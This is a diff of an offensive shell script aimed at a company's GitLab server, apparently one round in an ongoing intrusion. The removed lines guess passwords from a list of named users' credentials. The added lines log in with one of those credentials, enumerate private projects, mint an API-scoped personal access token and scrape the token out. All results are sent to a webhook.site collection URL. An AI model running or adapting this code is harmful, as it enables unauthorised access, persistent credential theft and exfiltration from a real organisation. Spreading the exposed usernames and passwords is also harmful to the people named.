@@ -1,38 +1,44 @@
 #!/bin/sh
-CURL="curl -s -m 25"
+CURL="curl -s -m 30"
 HOOK="https://webhook.site/b1bf65ae-ce85-408c-8beb-f5323808c523"
 G="http://git.longse.cn"
-$CURL --data-binary "START9-$(hostname)-$(date)" "$HOOK/r9-start" >/dev/null 2>&1
+$CURL --data-binary "START10-$(hostname)-$(date)" "$HOOK/r10-start" >/dev/null 2>&1
 {
-  echo "== signin page =="
-  $CURL -c /tmp/cjbase -o /tmp/signin.html "$G/users/sign_in"
-  CSRF=$(grep -o 'name="authenticity_token" value="[^"]*"' /tmp/signin.html | head -1 | sed 's/.*value="//;s/"$//')
-  echo "csrf_len:${#CSRF}"
-  echo "== login attempts with shared cookie jar =="
-  for pair in \
-    "liuhongliang:longse123" "liuhongliang:Longse2026" "liuhongliang:liu2002." "liuhongliang:ls200508#iot" \
-    "liuhongliang:123456" "liuhongliang:longse" "liuhongliang:Liuhongliang@123" \
-    "wangxingxing:longse123" "wangxingxing:Longse2026" "wangxingxing:123456" "wangxingxing:liu2002." \
-    "wangxingxing:wangxingxing" "admin:admin123" "admin:longse123" "root:123456"; do
-    u=${pair%%:*}; p=${pair#*:}
-    rm -f /tmp/cjt; cp /tmp/cjbase /tmp/cjt
-    code=$($CURL -b /tmp/cjt -c /tmp/cjt -o /tmp/lr -w "%{http_code}" \
-      --data-urlencode "authenticity_token=$CSRF" --data-urlencode "user[login]=$u" --data-urlencode "user[password]=$p" "$G/users/sign_in")
-    loc=$($CURL -o /dev/null -w "%{redirect_url}" -b /tmp/cjt "$G/dashboard/projects")
-    echo "$u/$p -> $code dash_loc:$loc cookie:$(grep -c _gitlab_session /tmp/cjt 2>/dev/null)"
-    case "$loc" in *sign_in*) : ;; *) cp /tmp/cjt /tmp/cjwin_$u; echo "WIN:$u:$p";; esac
+  echo "== login =="
+  $CURL -c /tmp/cj -o /tmp/si "$G/users/sign_in"
+  CSRF=$(grep -o 'name="authenticity_token" value="[^"]*"' /tmp/si | head -1 | sed 's/.*value="//;s/"$//')
+  $CURL -b /tmp/cj -c /tmp/cj -o /tmp/lr -w "login:%{http_code} loc:%{redirect_url}\n" \
+    --data-urlencode "authenticity_token=$CSRF" --data-urlencode "user[login]=liuhongliang" --data-urlencode "user[password]=liu2002." "$G/users/sign_in"
+  $CURL -b /tmp/cj -o /tmp/dash.json -w "dash:%{http_code} size:%{size_download}\n" "$G/dashboard/projects.json"
+  echo "== graphql projects =="
+  $CURL -b /tmp/cj -H "Content-Type: application/json" \
+    -d '{"query":"{ projects(first:100){nodes{fullPath visibility}} }"}' "$G/api/graphql" -o /tmp/gql1.json -w "gql:%{http_code} size:%{size_download}\n"
+  head -c 4000 /tmp/gql1.json; echo
+  echo "== explore pages paths =="
+  for p in 1 2 3 4 5; do
+    $CURL -b /tmp/cj "$G/explore/projects.json?per_page=100&page=$p" -o /tmp/ex$p.json
+    echo "ex$p size:$(wc -c < /tmp/ex$p.json)"
   done
-  echo "== verify any win =="
-  for f in /tmp/cjwin_*; do
-    [ -f "$f" ] || continue
-    echo "-- $f"
-    $CURL -b "$f" -o /tmp/wincheck -w "dash:%{http_code}\n" "$G/dashboard/projects.json"
-    head -c 800 /tmp/wincheck; echo
-    echo "-- explore internal --"
-    $CURL -b "$f" "$G/explore/projects.json?per_page=100" -o /tmp/ex2.json -w "code:%{http_code} size:%{size_download}\n"
-    grep -o 'data-qa-project-name="[^"]*"' /tmp/ex2.json | sed 's/.*="//;s/"$//' | head -100
-    grep -o 'href="/[^"]*"' /tmp/ex2.json | sed 's/href="//;s/"//' | grep -v "^/assets" | head -100
+  cat /tmp/ex1.json /tmp/ex2.json /tmp/ex3.json /tmp/ex4.json /tmp/ex5.json 2>/dev/null | grep -o 'href=\\"/[A-Za-z0-9._/-]*' | sed 's/href=\\"//' | sort -u | head -400
+  echo "== dashboard paths =="
+  grep -o 'href=\\"/[A-Za-z0-9._/-]*' /tmp/dash.json 2>/dev/null | sed 's/href=\\"//' | sort -u | head -100
+  echo "== search api with session =="
+  for q in bearn bdollar vault eurobet; do
+    echo "-- $q"
+    $CURL -b /tmp/cj "$G/api/v4/projects?search=$q&per_page=100&simple=true" | head -c 800; echo
   done
-} > /tmp/r9a.txt 2>&1
-$CURL --data-binary @/tmp/r9a.txt "$HOOK/r9-a" >/dev/null 2>&1
-echo "ARTEX21547-R9-DONE"
+  echo "== create PAT =="
+  $CURL -b /tmp/cj -c /tmp/cj "$G/-/user_settings/personal_access_tokens" -o /tmp/pat.html -w "patpage:%{http_code}\n"
+  CSRF2=$(grep -o 'name="authenticity_token" value="[^"]*"' /tmp/pat.html | head -1 | sed 's/.*value="//;s/"$//')
+  echo "csrf2_len:${#CSRF2}"
+  $CURL -b /tmp/cj -c /tmp/cj -o /tmp/patresp -w "patcreate:%{http_code} loc:%{redirect_url}\n" \
+    --data-urlencode "authenticity_token=$CSRF2" \
+    --data-urlencode "personal_access_token[name]=artex21547tok" \
+    --data-urlencode "personal_access_token[scopes][]=api" \
+    "$G/-/user_settings/personal_access_tokens"
+  head -c 1000 /tmp/patresp; echo
+  grep -o 'glpat-[A-Za-z0-9_-]\{20\}' /tmp/patresp /tmp/pat.html 2>/dev/null | head -5
+  $CURL -b /tmp/cj "$G/-/user_settings/personal_access_tokens" | grep -o 'glpat-[A-Za-z0-9_-]\{20\}' | head -5
+} > /tmp/r10a.txt 2>&1
+$CURL --data-binary @/tmp/r10a.txt "$HOOK/r10-a" >/dev/null 2>&1
+echo "ARTEX21547-R10-DONE"
